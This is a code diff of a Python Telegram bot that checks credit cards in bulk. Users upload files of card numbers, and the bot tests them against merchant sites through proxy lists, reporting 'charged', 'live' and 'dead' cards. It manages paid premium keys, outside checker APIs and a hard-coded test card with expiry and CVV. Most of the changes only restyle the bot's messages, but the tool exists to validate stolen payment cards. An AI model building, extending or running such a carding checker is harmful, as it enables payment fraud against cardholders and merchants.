 @bot.on(events.NewMessage(pattern='/addproxies'))
 async def cmd_addproxies(event):
     if not is_admin(event.sender_id):
         return
     _set_mode(event.sender_id, 'addproxies')
-    await event.reply(premium_emoji(f"""<b>📡 ADD PROXIES MODE — ACTIVE</b>
-━━━━━━━━━━━━━━━━━━━━
-Send a <b>.txt</b> file containing one proxy per line (ip:port).
+    await event.reply(premium_emoji(f"""<b>📡 ADD PROXIES — MODE ACTIVE</b>
+{D_TOP}
+Send a <b>.txt</b> file with one proxy per line (<code>ip:port</code>).
 Bot will live-check each, keep alive, drop dead.
 Saved to global <code>proxy.txt</code>.
-━━━━━━━━━━━━━━━━━━━━
-⏱ Mode expires in 10 minutes. Send any other command to cancel."""), parse_mode='html')
+{D_MID}
+⏱ Expires in 10 minutes.
+Send any other command to cancel.
+{D_BOT}"""), parse_mode='html')
 
 # ============================================================
-# USER — /myproxiesadd mode (personal proxy add)
+# USER — /myproxiesadd mode
 # ============================================================
 
 @bot.on(events.NewMessage(pattern='/myproxiesadd'))
@@ -1329,15 +1439,17 @@ async def cmd_myproxiesadd(event):
     user_id = event.sender_id
     _set_mode(user_id, 'myproxies')
     await event.reply(premium_emoji(f"""<b>📡 PERSONAL PROXY ADD — ACTIVE</b>
-━━━━━━━━━━━━━━━━━━━━
-Send a <b>.txt</b> file, one proxy per line (ip:port).
-Bot live-checks each, keeps alive, drops dead.
+{D_TOP}
+Send a <b>.txt</b> file, one proxy per line (<code>ip:port</code>).
+Bot will live-check each, keep alive, drop dead.
 Added to <b>your personal list</b> only.
-━━━━━━━━━━━━━━━━━━━━
-⏱ Mode expires in 10 minutes. Send any other command to cancel."""), parse_mode='html')
+{D_MID}
+⏱ Expires in 10 minutes.
+Send any other command to cancel.
+{D_BOT}"""), parse_mode='html')
 
 # ============================================================
-# FILE HANDLER — catches .txt uploads, dispatches by mode or default bulk
+# FILE HANDLER — .txt dispatcher
 # ============================================================
 
 @bot.on(events.NewMessage(func=lambda e: e.is_private and e.message and e.message.file and (e.message.file.name or '').endswith('.txt')))
@@ -1347,8 +1459,6 @@ async def txt_file_handler(event):
     user_id = event.sender_id
     save_user(user_id)
     mode = _get_mode(user_id)
-
-    # ---- ADMIN: addsites mode ----
     if mode == 'addsites':
         if not is_admin(user_id):
             _clear_mode(user_id)
@@ -1356,8 +1466,6 @@ async def txt_file_handler(event):
         _clear_mode(user_id)
         await _handle_add_sites(event, user_id)
         return
-
-    # ---- ADMIN: addproxies mode ----
     if mode == 'addproxies':
         if not is_admin(user_id):
             _clear_mode(user_id)
@@ -1365,19 +1473,16 @@ async def txt_file_handler(event):
         _clear_mode(user_id)
         await _handle_add_proxies(event, user_id, personal=False)
         return
-
-    # ---- USER: personal proxies mode ----
     if mode == 'myproxies':
         _clear_mode(user_id)
         await _handle_add_proxies(event, user_id, personal=True)
         return
-
-    # ---- DEFAULT: bulk CC check ----
     if not is_admin(user_id) and not is_premium(user_id):
         await event.reply(premium_emoji(f"""<b>🔒 PREMIUM ONLY</b>
-━━━━━━━━━━━━━━━━━━━━
+{D_TOP}
 Bulk file check is for premium users only.
-<b>👑 Contact:</b> {OWNER_NAME}"""), parse_mode='html')
+{D_BOT}
+<b>👑 Contact</b> ➜ <a href="tg://user?id={OWNER_ID}">{OWNER_NAME}</a>"""), parse_mode='html')
         return
     await _handle_bulk_check(event, user_id)
 
@@ -1390,10 +1495,10 @@ async def other_command_cancel(event):
     text = event.message.text.split()[0].lower()
     known = ('/start', '/cc', '/plan', '/redeem', '/key', '/mkey', '/keystats',
              '/addsites', '/addproxies', '/myproxiesadd', '/notice', '/testapis',
-             '/ban', '/unban', '/admin')
+             '/ban', '/unban', '/admin', '/apiadd', '/apirm', '/apilist',
+             '/sitecheck', '/proxycheck')
     if text in known:
-        return  # those have their own handlers
-    # any other slash command — clear any pending mode silently
+        return
     uid = event.sender_id
     if uid in pending_mode:
         _clear_mode(uid)
@@ -1403,32 +1508,31 @@ async def other_command_cancel(event):
 # ============================================================
 
 async def _handle_add_sites(event, user_id):
-    status_msg = await event.reply(premium_emoji("📥 Reading sites file..."), parse_mode='html')
+    status_msg = await event.reply(premium_emoji("📥 <b>Reading sites file...</b>"), parse_mode='html')
     try:
         file_path = await event.message.download_media()
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             content = f.read()
         os.remove(file_path)
     except Exception as e:
-        await status_msg.edit(premium_emoji(f"❌ Error reading file: {str(e)[:100]}"), parse_mode='html')
+        await status_msg.edit(premium_emoji(f"❌ <b>Error:</b> {str(e)[:100]}"), parse_mode='html')
         return
-
     lines = [ln.strip() for ln in content.splitlines() if ln.strip()]
-    # normalize urls
     urls = []
     for ln in lines:
         if not ln.startswith('http'):
             ln = 'https://' + ln
         urls.append(ln)
     urls = list(dict.fromkeys(urls))
-
     if not urls:
-        await status_msg.edit(premium_emoji("❌ No URLs found in file."), parse_mode='html')
+        await status_msg.edit(premium_emoji("❌ <b>No URLs found in file.</b>"), parse_mode='html')
         return
-
-    await status_msg.edit(premium_emoji(f"🔄 Live-checking {len(urls)} sites..."), parse_mode='html')
+    await status_msg.edit(premium_emoji(f"""<b>🔄 CHECKING SITES</b>
+{D_TOP}
+<b>Total</b> ➜ <code>{len(urls)}</code>
+<b>Status</b> ➜ Live checking...
+{D_BOT}"""), parse_mode='html')
     alive, dead = await fast_site_check(urls)
-
     existing = load_sites()
     added, skipped = [], 0
     for s in alive:
@@ -1438,61 +1542,68 @@ async def _handle_add_sites(event, user_id):
             existing.append(s)
             added.append(s)
     write_lines(SITES_FILE, existing)
-
     msg = f"""<b>✅ SITES ADDED</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>📄 Total in file:</b> <code>{len(urls)}</code>
-<b>✅ Alive added:</b> <code>{len(added)}</code>
-<b>❌ Dead dropped:</b> <code>{dead}</code>
-<b>⏭ Already existed:</b> <code>{skipped}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>📊 Global sites now:</b> <code>{len(existing)}</code>"""
+{D_TOP}
+<b>📄 In file</b>       ➜  <code>{len(urls)}</code>
+<b>✅ Alive added</b>   ➜  <code>{len(added)}</code>
+<b>❌ Dead dropped</b>  ➜  <code>{dead}</code>
+<b>⏭ Already there</b> ➜  <code>{skipped}</code>
+{D_MID}
+<b>📊 Global sites now</b> ➜ <code>{len(existing)}</code>
+{D_BOT}"""
     await status_msg.edit(premium_emoji(msg), parse_mode='html')
 
 async def _handle_add_proxies(event, user_id, personal=False):
-    status_msg = await event.reply(premium_emoji("📥 Reading proxies file..."), parse_mode='html')
+    status_msg = await event.reply(premium_emoji("📥 <b>Reading proxies file...</b>"), parse_mode='html')
     try:
         file_path = await event.message.download_media()
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             content = f.read()
         os.remove(file_path)
     except Exception as e:
-        await status_msg.edit(premium_emoji(f"❌ Error reading file: {str(e)[:100]}"), parse_mode='html')
+        await status_msg.edit(premium_emoji(f"❌ <b>Error:</b> {str(e)[:100]}"), parse_mode='html')
         return
-
     proxies_to_add = list(dict.fromkeys(ln.strip() for ln in content.splitlines() if ln.strip()))
     if not proxies_to_add:
-        await status_msg.edit(premium_emoji("❌ No proxies found in file."), parse_mode='html')
+        await status_msg.edit(premium_emoji("❌ <b>No proxies found in file.</b>"), parse_mode='html')
         return
     if len(proxies_to_add) > 1000:
         proxies_to_add = proxies_to_add[:1000]
-
-    await status_msg.edit(premium_emoji(f"🔄 Live-checking {len(proxies_to_add)} proxies..."), parse_mode='html')
-
+    await status_msg.edit(premium_emoji(f"""<b>🔄 CHECKING PROXIES</b>
+{D_TOP}
+<b>Total</b> ➜ <code>{len(proxies_to_add)}</code>
+<b>Status</b> ➜ Live checking...
+{D_BOT}"""), parse_mode='html')
     alive, dead = [], []
-    sem = asyncio.Semaphore(10)
-    async def _one(p):
+    timeout = aiohttp.ClientTimeout(total=15)
+    connector = aiohttp.TCPConnector(limit=40, ssl=False)
+    sem = asyncio.Semaphore(20)
+    async def _one(p, session):
         async with sem:
-            return p, await check_proxy(p)
-    for i in range(0, len(proxies_to_add), 10):
-        batch = proxies_to_add[i:i+10]
-        results = await asyncio.gather(*[_one(p) for p in batch], return_exceptions=True)
-        for item in results:
-            if isinstance(item, tuple):
-                p, res = item
-                if isinstance(res, dict) and res.get('alive'):
-                    alive.append(p)
+            r = await check_proxy(p, session=session)
+            return p, r
+    async with aiohttp.ClientSession(timeout=timeout, connector=connector) as session:
+        for i in range(0, len(proxies_to_add), 20):
+            batch = proxies_to_add[i:i+20]
+            results = await asyncio.gather(*[_one(p, session) for p in batch], return_exceptions=True)
+            for item in results:
+                if isinstance(item, tuple):
+                    p, res = item
+                    if isinstance(res, dict) and res.get('alive'):
+                        alive.append(p)
+                    else:
+                        dead.append(p)
                 else:
-                    dead.append(p)
-            else:
-                dead.append("?")
-        try:
-            await status_msg.edit(premium_emoji(
-                f"🔄 Checking {min(i+10, len(proxies_to_add))}/{len(proxies_to_add)}... (✅ {len(alive)} alive | ❌ {len(dead)} dead)"
-            ), parse_mode='html')
-        except Exception:
-            pass
-
+                    dead.append("?")
+            try:
+                await status_msg.edit(premium_emoji(f"""<b>🔄 CHECKING PROXIES</b>
+{D_TOP}
+<b>Checked</b> ➜ <code>{min(i+20, len(proxies_to_add))}/{len(proxies_to_add)}</code>
+<b>✅ Alive</b> ➜ <code>{len(alive)}</code>
+<b>❌ Dead</b>  ➜ <code>{len(dead)}</code>
+{D_BOT}"""), parse_mode='html')
+            except Exception:
+                pass
     if personal:
         added, skipped = 0, 0
         existing = await get_user_proxies(user_id)
@@ -1504,13 +1615,14 @@ async def _handle_add_proxies(event, user_id, personal=False):
                 added += 1
         total = len(await get_user_proxies(user_id))
         msg = f"""<b>✅ PERSONAL PROXIES ADDED</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>📄 Total in file:</b> <code>{len(proxies_to_add)}</code>
-<b>✅ Alive added:</b> <code>{added}</code>
-<b>❌ Dead dropped:</b> <code>{len(dead)}</code>
-<b>⏭ Already existed:</b> <code>{skipped}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>📊 Your proxies now:</b> <code>{total}</code>"""
+{D_TOP}
+<b>📄 In file</b>       ➜  <code>{len(proxies_to_add)}</code>
+<b>✅ Alive added</b>   ➜  <code>{added}</code>
+<b>❌ Dead dropped</b>  ➜  <code>{len(dead)}</code>
+<b>⏭ Already there</b> ➜  <code>{skipped}</code>
+{D_MID}
+<b>📊 Your proxies now</b> ➜ <code>{total}</code>
+{D_BOT}"""
     else:
         existing = load_proxies()
         added, skipped = 0, 0
@@ -1522,26 +1634,27 @@ async def _handle_add_proxies(event, user_id, personal=False):
                 added += 1
         write_lines(PROXY_FILE, existing)
         msg = f"""<b>✅ GLOBAL PROXIES ADDED</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>📄 Total in file:</b> <code>{len(proxies_to_add)}</code>
-<b>✅ Alive added:</b> <code>{added}</code>
-<b>❌ Dead dropped:</b> <code>{len(dead)}</code>
-<b>⏭ Already existed:</b> <code>{skipped}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>📊 Global proxies now:</b> <code>{len(existing)}</code>"""
+{D_TOP}
+<b>📄 In file</b>       ➜  <code>{len(proxies_to_add)}</code>
+<b>✅ Alive added</b>   ➜  <code>{added}</code>
+<b>❌ Dead dropped</b>  ➜  <code>{len(dead)}</code>
+<b>⏭ Already there</b> ➜  <code>{skipped}</code>
+{D_MID}
+<b>📊 Global proxies now</b> ➜ <code>{len(existing)}</code>
+{D_BOT}"""
     await status_msg.edit(premium_emoji(msg), parse_mode='html')
 
 async def _handle_bulk_check(event, user_id):
     status_msg = None
     try:
-        status_msg = await event.reply(premium_emoji("📥 **Processing file...**"), parse_mode='html')
+        status_msg = await event.reply(premium_emoji("📥 <b>Processing file...</b>"), parse_mode='html')
         file_path = await event.message.download_media()
         async with aiofiles.open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             content = await f.read()
         os.remove(file_path)
         cards = extract_cc(content)
         if not cards:
-            await status_msg.edit(premium_emoji("❌ No valid cards found!"))
+            await status_msg.edit(premium_emoji("❌ <b>No valid cards found.</b>"), parse_mode='html')
             return
         if is_admin(user_id):
             cards = cards[:100000]
@@ -1551,9 +1664,14 @@ async def _handle_bulk_check(event, user_id):
             cards = cards[:2000]
         sites, proxies = load_sites(), load_proxies()
         if not sites or not proxies:
-            await status_msg.edit(premium_emoji("❌ No sites or proxies available!"))
+            await status_msg.edit(premium_emoji("❌ <b>No sites or proxies available.</b>"), parse_mode='html')
             return
-        await status_msg.edit(premium_emoji(f"⚡ **Checking {len(cards)} cards...**"), parse_mode='html')
+        await status_msg.edit(premium_emoji(f"""<b>⚡ STARTING BULK CHECK</b>
+{D_TOP}
+<b>📊 Cards</b> ➜ <code>{len(cards)}</code>
+<b>🌐 Sites</b> ➜ <code>{len(sites)}</code>
+<b>📡 Proxies</b> ➜ <code>{len(proxies)}</code>
+{D_BOT}"""), parse_mode='html')
         results = {
             'charged': [], 'approved': [], 'dead': [], 'error_cards': [],
             'api_errors': 0, 'total': len(cards), 'checked': 0, 'start_time': time.time(),
@@ -1584,14 +1702,15 @@ async def _handle_bulk_check(event, user_id):
         elapsed = int(time.time() - results['start_time'])
         mins, secs = elapsed // 60, elapsed % 60
         final = f"""<b>✅ CHECK COMPLETE</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>📊 Total:</b> <code>{results['total']}</code>
-<b>⏱️ Time:</b> <code>{mins}m {secs}s</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>💎 Charged:</b> <code>{len(results['charged'])}</code>
-<b>🔥 Live:</b> <code>{len(results['approved'])}</code>
-<b>❌ Dead:</b> <code>{len(results['dead'])}</code>
-<b>⚠️ Errors:</b> <code>{len(results['error_cards'])}</code>"""
+{D_TOP}
+<b>📊 Total</b>     ➜  <code>{results['total']}</code>
+<b>⏱ Time</b>      ➜  <code>{mins}m {secs}s</code>
+{D_MID}
+<b>💎 Charged</b>   ➜  <code>{len(results['charged'])}</code>
+<b>🔥 Live</b>      ➜  <code>{len(results['approved'])}</code>
+<b>❌ Dead</b>      ➜  <code>{len(results['dead'])}</code>
+<b>⚠️ Errors</b>    ➜  <code>{len(results['error_cards'])}</code>
+{D_BOT}"""
         try:
             await status_msg.edit(premium_emoji(final), parse_mode='html')
         except Exception:
@@ -1602,7 +1721,7 @@ async def _handle_bulk_check(event, user_id):
         log.warning(f"_handle_bulk_check error: {e}")
         try:
             if status_msg:
-                await status_msg.edit(premium_emoji(f"❌ Error: {str(e)[:100]}"), parse_mode='html')
+                await status_msg.edit(premium_emoji(f"❌ <b>Error:</b> {str(e)[:100]}"), parse_mode='html')
         except Exception:
             pass
 
@@ -1624,10 +1743,11 @@ async def plan_cmd(event):
         plan, expiry = "⭐ FREE", "N/A"
     usage = get_daily_usage(user_id)
     msg = f"""<b>📊 YOUR PLAN</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>💠 Plan:</b> {plan}
-<b>⏳ Expiry:</b> <code>{expiry}</code>
-<b>📊 Today's Usage:</b> <code>{usage}/150</code>"""
+{D_TOP}
+<b>💠 Plan</b>       ➜  {plan}
+<b>⏳ Expiry</b>     ➜  <code>{expiry}</code>
+<b>📈 Usage today</b> ➜  <code>{usage}/150</code>
+{D_BOT}"""
     await event.reply(premium_emoji(msg), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern='/redeem'))
@@ -1641,21 +1761,22 @@ async def redeem_cmd(event):
     key = parts[1].strip().upper()
     result = redeem_multi_device_key(key, user_id)
     if result == "success":
-        await event.reply(premium_emoji(f"""<b>🎉 PREMIUM ACTIVATED!</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>💎 Status:</b> PREMIUM ACTIVE
-<b>👤 User:</b> <code>{user_id}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>✅ Benefits:</b>
+        await event.reply(premium_emoji(f"""<b>🎉 PREMIUM ACTIVATED</b>
+{D_TOP}
+<b>💎 Status</b>  ➜  PREMIUM ACTIVE
+<b>👤 User</b>    ➜  <code>{user_id}</code>
+{D_MID}
+<b>✅ Benefits</b>
 • Unlimited Checks
 • No Daily Limit
-• Bulk File Support"""), parse_mode='html')
+• Bulk File Support
+{D_BOT}"""), parse_mode='html')
         return
     if result == "device_limit_reached":
-        await event.reply(premium_emoji("❌ **Device limit reached for this key!**"))
+        await event.reply(premium_emoji("❌ <b>Device limit reached for this key.</b>"))
         return
     if result == "used":
-        await event.reply(premium_emoji("❌ **Key already used by you!**"))
+        await event.reply(premium_emoji("❌ <b>Key already used by you.</b>"))
         return
     lines = read_lines(KEYS_FILE)
     new_lines = []
@@ -1679,20 +1800,25 @@ async def redeem_cmd(event):
             new_lines.append(line)
     if found:
         write_lines(KEYS_FILE, new_lines)
-        await event.reply(premium_emoji(f"""<b>🎉 PREMIUM ACTIVATED!</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>💎 Status:</b> PREMIUM ACTIVE
-<b>👤 User:</b> <code>{user_id}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>✅ Benefits:</b>
+        await event.reply(premium_emoji(f"""<b>🎉 PREMIUM ACTIVATED</b>
+{D_TOP}
+<b>💎 Status</b>  ➜  PREMIUM ACTIVE
+<b>👤 User</b>    ➜  <code>{user_id}</code>
+{D_MID}
+<b>✅ Benefits</b>
 • Unlimited Checks
 • No Daily Limit
-• Bulk File Support"""), parse_mode='html')
+• Bulk File Support
+{D_BOT}"""), parse_mode='html')
     else:
         if result == "already_premium":
-            await event.reply(premium_emoji("⚠️ **You are already premium!**"))
+            await event.reply(premium_emoji("⚠️ <b>You are already premium.</b>"))
         else:
-            await event.reply(premium_emoji(f"❌ **Invalid or expired key!**\nContact {OWNER_NAME}"))
+            await event.reply(premium_emoji(f"""<b>❌ INVALID KEY</b>
+{D_TOP}
+Key not found or already used.
+{D_BOT}
+<b>👑 Contact</b> ➜ <a href="tg://user?id={OWNER_ID}">{OWNER_NAME}</a>"""), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern=r'^/key\s+(\d+)\s+(\d+)'))
 async def gen_keys_cmd(event):
@@ -1701,10 +1827,10 @@ async def gen_keys_cmd(event):
     count = int(event.pattern_match.group(1))
     days = int(event.pattern_match.group(2))
     if count <= 0 or days <= 0:
-        await event.reply(premium_emoji("❌ Count and days must be positive!"))
+        await event.reply(premium_emoji("❌ Count and days must be positive."))
         return
     if count > 1000:
-        await event.reply(premium_emoji("❌ Max 1000 keys per batch!"))
+        await event.reply(premium_emoji("❌ Max 1000 keys per batch."))
         return
     keys = []
     for _ in range(count):
@@ -1716,7 +1842,11 @@ async def gen_keys_cmd(event):
     filename = f"keys_{int(time.time())}.txt"
     with open(filename, "w") as f:
         f.write("\n".join(k.split("|")[0] for k in keys))
-    await event.reply(premium_emoji(f"🔑 **{count} keys generated** ({days} days each)"), file=filename, parse_mode='html')
+    await event.reply(premium_emoji(f"""<b>🔑 KEYS GENERATED</b>
+{D_TOP}
+<b>Count</b> ➜ <code>{count}</code>
+<b>Days</b>  ➜ <code>{days}</code>
+{D_BOT}"""), file=filename, parse_mode='html')
     os.remove(filename)
 
 @bot.on(events.NewMessage(pattern=r'^/mkey\s+(\d+)\s+(\d+)'))
@@ -1726,16 +1856,16 @@ async def gen_multi_key_cmd(event):
     days = int(event.pattern_match.group(1))
     limit = int(event.pattern_match.group(2))
     if days <= 0 or limit <= 0:
-        await event.reply(premium_emoji("❌ Days and limit must be positive!"))
+        await event.reply(premium_emoji("❌ Days and limit must be positive."))
         return
     key = generate_multi_device_key(days, limit)
     await event.reply(premium_emoji(f"""<b>🔐 MULTI-DEVICE KEY</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>🔑 Key:</b> <code>{key}</code>
-<b>💎 Days:</b> <code>{days}</code>
-<b>📱 Devices:</b> <code>{limit}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>💡 Users redeem with <code>/redeem {key}</code></b>"""), parse_mode='html')
+{D_TOP}
+<b>🔑 Key</b>     ➜  <code>{key}</code>
+<b>💎 Days</b>    ➜  <code>{days}</code>
+<b>📱 Devices</b> ➜  <code>{limit}</code>
+{D_BOT}
+Redeem: <code>/redeem {key}</code>"""), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern='/keystats'))
 async def key_stats_cmd(event):
@@ -1748,7 +1878,7 @@ async def key_stats_cmd(event):
     key = parts[1].strip()
     key_info = get_key_info(key)
     if not key_info:
-        await event.reply(premium_emoji("❌ Key not found!"))
+        await event.reply(premium_emoji("❌ Key not found."))
         return
     devices_used = key_info.get('used', 0)
     device_limit = key_info.get('limit', 0) or 1
@@ -1756,23 +1886,24 @@ async def key_stats_cmd(event):
     created = key_info.get('created', 'Unknown')
     users_list = key_info.get('users', [])
     progress = "🟢" * devices_used + "⚪" * max(0, device_limit - devices_used)
-    users_text = "\n".join([f"<code>{uid}</code>" for uid in users_list]) if users_list else "No users yet"
-    msg = f"""<b>📊 KEY STATISTICS</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>🔑 Key:</b> <code>{key[:20]}...</code>
-<b>💎 Plan:</b> {days} days
-<b>📱 Devices:</b> {devices_used}/{device_limit}
-<b>📊 Progress:</b> {progress}
-<b>📅 Created:</b> {created}
-━━━━━━━━━━━━━━━━━━━━
-<b>👥 Redeemed Users:</b>
+    users_text = "\n".join([f"• <code>{uid}</code>" for uid in users_list]) if users_list else "No users yet"
+    msg = f"""<b>📊 KEY STATS</b>
+{D_TOP}
+<b>🔑 Key</b>     ➜  <code>{key[:24]}…</code>
+<b>💎 Plan</b>    ➜  {days} days
+<b>📱 Devices</b> ➜  {devices_used}/{device_limit}
+<b>📊 Progress</b> ➜ {progress}
+<b>📅 Created</b> ➜  {created}
+{D_MID}
+<b>👥 Redeemed</b>
 {users_text}
-━━━━━━━━━━━━━━━━━━━━
-<b>📈 Used:</b> {devices_used}/{device_limit} ({(devices_used/device_limit*100):.1f}%)"""
+{D_MID}
+<b>📈 Used</b> ➜ {devices_used}/{device_limit} ({(devices_used/device_limit*100):.1f}%)
+{D_BOT}"""
     await event.reply(premium_emoji(msg), parse_mode="html")
 
 # ============================================================
-# ADMIN PANEL — APIs, sites, proxies all runtime-managed
+# ADMIN PANEL — redesigned
 # ============================================================
 
 @bot.on(events.NewMessage(pattern='/admin'))
@@ -1788,34 +1919,53 @@ async def admin_panel(event):
     multi_keys = len(load_keys())
     apis = len(api_list())
     msg = f"""<b>👑 ADMIN PANEL</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>👥 Users:</b> <code>{users}</code>
-<b>🌐 Sites:</b> <code>{sites}</code>
-<b>📡 Proxies:</b> <code>{proxies}</code>
-<b>🔌 APIs:</b> <code>{apis}</code>
-<b>💎 Premium:</b> <code>{premium}</code>
-<b>🚫 Banned:</b> <code>{banned}</code>
-<b>🔑 Keys:</b> <code>{keys}</code>
-<b>🔐 Multi-Keys:</b> <code>{multi_keys}</code>
-━━━━━━━━━━━━━━━━━━━━
-<b>Commands:</b>
-<code>/addsites</code> — enter site-add mode → send .txt
-<code>/addproxies</code> — enter proxy-add mode → send .txt
-<code>/apiadd name url</code> — add API
-<code>/apirm name</code> — remove API
-<code>/apilist</code> — list APIs
-<code>/testapis</code> — ping all APIs
-<code>/key count days</code> — single-use keys
-<code>/mkey days limit</code> — multi-device key
-<code>/keystats KEY</code> — key info
-<code>/ban ID</code> · <code>/unban ID</code>
+{D_TOP}
+<b>👥 Users</b>       ➜  <code>{users}</code>
+<b>💎 Premium</b>     ➜  <code>{premium}</code>
+<b>🚫 Banned</b>      ➜  <code>{banned}</code>
+{D_MID}
+<b>🌐 Sites</b>       ➜  <code>{sites}</code>
+<b>📡 Proxies</b>     ➜  <code>{proxies}</code>
+<b>🔌 APIs</b>        ➜  <code>{apis}</code>
+{D_MID}
+<b>🔑 Keys</b>        ➜  <code>{keys}</code>
+<b>🔐 Multi-Keys</b>  ➜  <code>{multi_keys}</code>
+{D_BOT}"""
+    await event.reply(premium_emoji(msg), parse_mode='html')
+
+@bot.on(events.NewMessage(pattern='/helpadmin'))
+async def help_admin_cmd(event):
+    if not is_admin(event.sender_id):
+        return
+    msg = f"""<b>📖 ADMIN COMMANDS</b>
+{D_TOP}
+<b>🌐 Sites</b>
+<code>/addsites</code> — arm mode, send .txt
+<code>/sitecheck</code> — prune dead sites
+
+<b>📡 Proxies</b>
+<code>/addproxies</code> — arm mode, send .txt
+<code>/proxycheck</code> — prune dead proxies
+
+<b>🔌 APIs</b>
+<code>/apiadd name url</code> — add
+<code>/apirm name</code> — remove
+<code>/apilist</code> — list
+<code>/testapis</code> — ping all
+
+<b>🔑 Keys</b>
+<code>/key count days</code> — single-use
+<code>/mkey days limit</code> — multi-device
+<code>/keystats KEY</code> — info
+
+<b>👥 Users</b>
+<code>/ban ID</code>  ·  <code>/unban ID</code>
 <code>/Notice text</code> — broadcast
-<code>/sitecheck</code> — prune dead sites from sites.txt
-<code>/proxycheck</code> — prune dead proxies from proxy.txt"""
+{D_BOT}"""
     await event.reply(premium_emoji(msg), parse_mode='html')
 
 # ============================================================
-# API management — runtime, admin only
+# API management
 # ============================================================
 
 @bot.on(events.NewMessage(pattern=r'^/apiadd\s+(\S+)\s+(.+)'))
@@ -1828,7 +1978,11 @@ async def api_add_cmd(event):
         await event.reply(premium_emoji("❌ URL must start with http(s)://"))
         return
     api_add(name, url)
-    await event.reply(premium_emoji(f"✅ <b>API added:</b> <code>{name}</code>\n<code>{url}</code>"), parse_mode='html')
+    await event.reply(premium_emoji(f"""<b>✅ API ADDED</b>
+{D_TOP}
+<b>Name</b> ➜ <code>{name}</code>
+<b>URL</b>  ➜ <code>{url}</code>
+{D_BOT}"""), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern=r'^/apirm\s+(\S+)'))
 async def api_rm_cmd(event):
@@ -1838,7 +1992,7 @@ async def api_rm_cmd(event):
     if api_remove(name):
         await event.reply(premium_emoji(f"✅ <b>API removed:</b> <code>{name}</code>"), parse_mode='html')
     else:
-        await event.reply(premium_emoji(f"❌ API not found: <code>{name}</code>"), parse_mode='html')
+        await event.reply(premium_emoji(f"❌ <b>API not found:</b> <code>{name}</code>"), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern='/apilist'))
 async def api_list_cmd(event):
@@ -1848,15 +2002,17 @@ async def api_list_cmd(event):
     if not apis:
         await event.reply(premium_emoji("❌ No APIs configured."))
         return
-    lines = [f"<code>{k}</code> → <code>{v[:80]}</code>" for k, v in apis.items()]
-    msg = f"<b>🔌 APIs ({len(apis)})</b>\n━━━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines)
+    lines = [f"<b>{k}</b>  ➜  <code>{v[:80]}</code>" for k, v in apis.items()]
+    msg = f"""<b>🔌 CONFIGURED APIs ({len(apis)})</b>
+{D_TOP}
+""" + "\n".join(lines) + f"\n{D_BOT}"
     await event.reply(premium_emoji(msg), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern='/testapis'))
 async def test_apis_cmd(event):
     if not is_admin(event.sender_id):
         return
-    status = await event.reply(premium_emoji("🔄 **Testing APIs...**"), parse_mode='html')
+    status = await event.reply(premium_emoji("🔄 <b>Testing APIs...</b>"), parse_mode='html')
     test_card = "5154623245618097|03|2032|156"
     test_site = "https://paperieplanning.com"
     proxies = load_proxies()
@@ -1864,7 +2020,7 @@ async def test_apis_cmd(event):
     lines = []
     for name, url in api_list().items():
         if not url:
-            lines.append(f"<b>{name}:</b> ❌ Empty")
+            lines.append(f"<b>{name}</b> ➜ ❌ Empty")
             continue
         try:
             full = f"{url}?site={test_site}&cc={test_card}&proxy={proxy}"
@@ -1872,14 +2028,16 @@ async def test_apis_cmd(event):
                 async with session.get(full) as resp:
                     raw = await resp.json(content_type=None)
             resp_msg = str(raw.get('Response', ''))[:60]
-            lines.append(f"<b>{name}:</b> ✅ {resp.status} — {resp_msg}")
+            lines.append(f"<b>{name}</b> ➜ ✅ {resp.status} · {resp_msg}")
         except Exception as e:
-            lines.append(f"<b>{name}:</b> ❌ {str(e)[:60]}")
-    msg = "<b>🧪 API TEST RESULTS</b>\n━━━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines)
+            lines.append(f"<b>{name}</b> ➜ ❌ {str(e)[:60]}")
+    msg = f"""<b>🧪 API TEST RESULTS</b>
+{D_TOP}
+""" + "\n".join(lines) + f"\n{D_BOT}"
     await status.edit(premium_emoji(msg), parse_mode='html')
 
 # ============================================================
-# ADMIN — prune dead sites/proxies from global lists
+# ADMIN — prune dead sites/proxies
 # ============================================================
 
 @bot.on(events.NewMessage(pattern='/sitecheck'))
@@ -1890,15 +2048,16 @@ async def site_check_cmd(event):
     if not sites:
         await event.reply(premium_emoji("❌ No sites to check."))
         return
-    status = await event.reply(premium_emoji("🔄 **Pruning dead sites...**"), parse_mode='html')
+    status = await event.reply(premium_emoji("🔄 <b>Pruning dead sites...</b>"), parse_mode='html')
     alive, dead = await fast_site_check(sites)
     if alive:
         write_lines(SITES_FILE, alive)
     msg = f"""<b>✅ SITES PRUNED</b>
-━━━━━━━━━━━━━━━━━━━━
-<b>✅ Alive kept:</b> <code>{len(alive)}</code>
-<b>❌ Dead removed:</b> <code>{dead}</code>
-<b>📊 Now in list:</b> <code>{len(alive)}</code>"""
+{D_TOP}
+<b>✅ Alive kept</b>    ➜  <code>{len(alive)}</code>
+<b>❌ Dead removed</b>  ➜  <code>{dead}</code>
+<b>📊 List now</b>      ➜  <code>{len(alive)}</code>
+{D_BOT}"""
     await status.edit(premium_emoji(msg), parse_mode='html')
 
 @bot.on(events.NewMessage(pattern='/proxycheck'))
@@ -1909,31 +2068,44 @@ async def proxy_check_cmd(event):
     if not proxies:
